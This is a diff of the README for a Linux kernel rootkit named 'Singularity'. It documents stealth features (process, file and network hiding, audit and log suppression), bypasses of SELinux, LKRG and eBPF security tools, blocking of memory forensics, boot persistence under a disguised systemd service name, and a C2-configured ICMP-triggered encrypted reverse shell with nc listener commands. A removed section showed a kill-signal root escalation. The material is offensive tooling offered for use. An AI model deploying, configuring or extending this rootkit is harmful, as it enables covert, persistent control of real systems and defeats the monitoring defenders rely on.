@@ -4,7 +4,7 @@
 
 > *"Shall we give forensics a little work?"*
 
-**Singularity** is a powerful Linux Kernel Module (LKM) rootkit designed for modern 6.x kernels. It provides comprehensive stealth capabilities through advanced system call hooking via ftrace infrastructure.
+**Singularity** is a powerful Linux Kernel Module (LKM) rootkit with broad cross-kernel support (3.10 through 6.12+). It provides comprehensive stealth capabilities through advanced system call hooking via ftrace (≥4.17) or kprobe (pre-4.17) infrastructure, automatically selected at load time.
 
 **Full Research Article (outdated version)**: [Singularity: A Final Boss Linux Kernel Rootkit](https://blog.kyntra.io/Singularity-A-final-boss-linux-kernel-rootkit)
 
@@ -23,10 +23,9 @@ Singularity is a sophisticated rootkit that operates at the kernel level, provid
 - **Process Hiding**: Make any process completely invisible to the system
 - **File & Directory Hiding**: Conceal files using pattern matching
 - **Network Stealth**: Hide TCP/UDP connections, ports, and conntrack entries
-- **Privilege Escalation**: Signal-based instant root access
 - **Log Sanitization**: Filter kernel logs and system journals in real-time
 - **Self-Hiding**: Remove itself from module lists and system monitoring
-- **Remote Access**: ICMP-triggered reverse shell with automatic hiding
+- **Remote Access**: ChaCha20-encrypted ICMP-triggered reverse shell with automatic hiding
 - **Anti-Detection**: Evade eBPF-based runtime security tools (Falco, Tracee), bypass Linux Kernel Runtime Guard (LKRG), and prevent io_uring bypass attempts
 - **Audit Evasion**: Drop audit messages for hidden processes at netlink level with statistics tracking and socket inode filtering
 - **Memory Forensics Evasion**: Block LiME and AVML acquisition; zero module pages and hidden task_structs in physical dumps; filter /proc/kcore, /proc/kallsyms, /proc/vmallocinfo
@@ -37,10 +36,13 @@ Singularity is a sophisticated rootkit that operates at the kernel level, provid
 - **SELinux Evasion**: Automatic SELinux enforcing mode bypass on ICMP trigger
 - **LKRG Bypass**: Evade Linux Kernel Runtime Guard detection mechanisms
 - **eBPF Security Bypass**: Hide processes from eBPF-based runtime security tools (Falco, Tracee)
+- **Cross-Kernel Support**: Runs on kernels 3.10 through 6.12+ — CentOS 7, Ubuntu 16.04/20.04/24.04, Debian 12, and more
+- **Automatic Hook Backend**: ftrace on kernels ≥4.17, kprobe-based fallback on older kernels — no manual selection required
+- **Persistence**: Survives reboots via initrd (Ubuntu/Debian), dracut (CentOS/RHEL), or systemd service (kernel 4.4)
 
 ## Features
 
-- Signal-based privilege elevation (kill -59)
+- Signal-based process hiding (kill -59)
 - Complete process hiding from /proc and monitoring tools
 - Pattern-based filesystem hiding for files and directories
 - Network connection concealment from netstat, ss, conntrack, and packet analyzers
@@ -68,12 +70,30 @@ Singularity is a sophisticated rootkit that operates at the kernel level, provid
 - SELinux enforcing mode bypass capability for ICMP-triggered shells
 - LKRG integrity checks bypass for hidden processes
 - Falco event hiding via BPF ringbuffer and perf event interception
+- Cross-kernel compatibility: 3.10 (CentOS 7) through 6.12+ tested and validated
+- Automatic hook backend selection: ftrace (≥4.17) or kprobe (<4.17) chosen at load time
+- Persistence across reboots: initrd/initramfs-tools (Ubuntu/Debian), dracut (CentOS 7), systemd kmod-net-mgr.service (kernel 4.4)
+- ChaCha20-encrypted ICMP reverse shell payload with stager supporting init_module and finit_module(memfd)
+- BPF ring-buffer telemetry filtering to suppress hidden-process events in Falco, Tracee, and bpftool
+
+## Kernel Compatibility
+
+| Kernel | Distribution | Hook Backend | Persistence |
+|--------|-------------|--------------|-------------|
+| 3.10 | CentOS 7 | kprobe | dracut (`usr/lib/dracut`) |
+| 4.4 | Ubuntu 16.04 | kprobe | systemd (`kmod-net-mgr.service`, After=sshd) |
+| 5.4 | Ubuntu 20.04 | ftrace | initrd (initramfs-tools) |
+| 6.1 | Debian 12 | ftrace | initrd (initramfs-tools) |
+| 6.8 | Ubuntu 24.04 | ftrace | initrd (initramfs-tools) |
+| 6.12 | Debian 13 / Ubuntu 24.04 HWE | ftrace | initrd (initramfs-tools) |
+
+Hook backend is selected automatically at load time by `hook_helper.h` — no manual configuration needed.
 
 ## Installation
 
 ### Prerequisites
 
-- Linux kernel 6.x
+- Linux kernel 3.10 through 6.12+ (see compatibility table below)
 - Kernel headers for your running kernel
 - GCC and Make
 - Root access
@@ -103,30 +123,23 @@ That's it. The module automatically:
 
 ## Configuration
 
-### Set Your Server IP and Port
+### Build Configuration via `config.mk`
 
-**Edit `include/core.h`:**
-```c
-#define YOUR_SRV_IP "192.168.1.100"  // Change this to your server IP
-#define YOUR_SRV_IPv6 { .s6_addr = { [15] = 1 } }  // IPv6 if needed
+All settings live in `config.mk` — no need to edit individual C headers. Copy the example and fill in your values before building:
+
+```bash
+nano config.mk   # edit in-place, or: cp config.mk.example config.mk
 ```
 
-**Edit `modules/icmp.c`:**
-```c
-#define SRV_PORT "8081"  // Change this to your desired port
-```
+| Variable | Default | Description |
+|----------|---------|-------------|
+| `C2_IP` | *(required)* | C2 server IP address the reverse shell connects back to |
+| `C2_PORT` | `8443` | C2 listener port (also auto-applied to network hiding) |
+| `TRIGGER_SECRET` | *(required)* | Secret embedded in the ICMP trigger payload |
+| `MODULE_NAME` | `net_core_helper` | Name the module registers under (affects hiding patterns) |
 
-**Edit `modules/bpf_hook.c`:**
-```c
-#define HIDDEN_PORT 8081  // Must match SRV_PORT
-```
+The build system propagates all values automatically. `C2_PORT` is used consistently across the ICMP shell, TCP/UDP hiding, and the BPF hook — no need to keep multiple files in sync.
 
-**Edit `modules/hiding_tcp.c`:**
-```c
-#define PORT 8081  // Must match SRV_PORT
-```
-
-**Important**: All port definitions must match for proper network hiding and ICMP reverse shell functionality.
 
 ## Usage
 
@@ -169,33 +182,21 @@ cd singularity
 <img src="https://i.imgur.com/a8eb6KS.png">
 </p>
 
-### Become Root
-
-**Signal-based method:**
-```bash
-kill -59 $$
-id  # uid=0(root)
-```
-
-<p align="center">
-<img src="https://i.imgur.com/jCoi0LV.png">
-</p>
-
 ### Hide Network Connections
 
-Connections on your configured port (default: 8081) are automatically hidden:
+Connections on your configured port (default: `C2_PORT=8443`) are automatically hidden:
 ```bash
-nc -lvnp 8081
+nc -lvnp 8443
 
 # Invisible to all monitoring
-ss -tulpn | grep 8081        # (no output)
-netstat -tulpn | grep 8081   # (no output)
-lsof -i :8081                # (no output)
-cat /proc/net/nf_conntrack | grep 8081  # (no output)
+ss -tulpn | grep 8443        # (no output)
+netstat -tulpn | grep 8443   # (no output)
+lsof -i :8443                # (no output)
+cat /proc/net/nf_conntrack | grep 8443  # (no output)
 
 # Even advanced netlink queries are filtered
-ss -tapen | grep 8081        # (no output)
-conntrack -L | grep 8081     # (no output)
+ss -tapen | grep 8443        # (no output)
+conntrack -L | grep 8443     # (no output)
 ```
 
 Packets are dropped at raw socket level (tpacket_rcv) and hidden from:
@@ -213,8 +214,7 @@ Packets are dropped at raw socket level (tpacket_rcv) and hidden from:
 Trigger a hidden reverse shell remotely with automatic SELinux bypass:
 
 **1. Start listener:**
-```bash
-nc -lvnp 8081  # Use your configured port
+nc -lvnp 8443  # Use your configured C2_PORT
 ```
 
 **2. Send ICMP trigger:**
@@ -247,7 +247,7 @@ The bpf_hook.c module implements a sophisticated anti-detection system against e
 
 **Protected resources**:
 - Hidden processes and their entire process tree (up to 10 parent levels)
-- Network connections on configured port (default: 8081) or to configured IP address
+- Network connections on configured port (default: 8443) or to configured IP address
 - Socket inodes associated with hidden processes
 
 **Interception points**:
@@ -487,6 +487,10 @@ Hidden processes and connections generate zero events visible to eBPF security t
 | 6.14.0-37-generic | Ubuntu 24.04 | Stable | LKRG and Falco bypass validated |
 | 6.12.25-amd64 | Kali Linux | Stable | Kali 6.12.25-1kali1 |
 | 6.19.14+kali-amd64 | Kali Linux | Stable | LiME resistance and AVML block validated |
+| 3.10.0-1160.el7.x86_64 | CentOS 7 | Stable | kprobe backend; dracut persistence |
+| 4.4.0-210-generic | Ubuntu 16.04 LTS | Stable | kprobe backend; systemd persistence |
+| 5.4.0-204-generic | Ubuntu 20.04 LTS | Stable | ftrace backend; initrd persistence |
+| 6.1.0-37-amd64 | Debian 12 (Bookworm) | Stable | ftrace backend; initrd persistence |
 
 ## The Plot
 
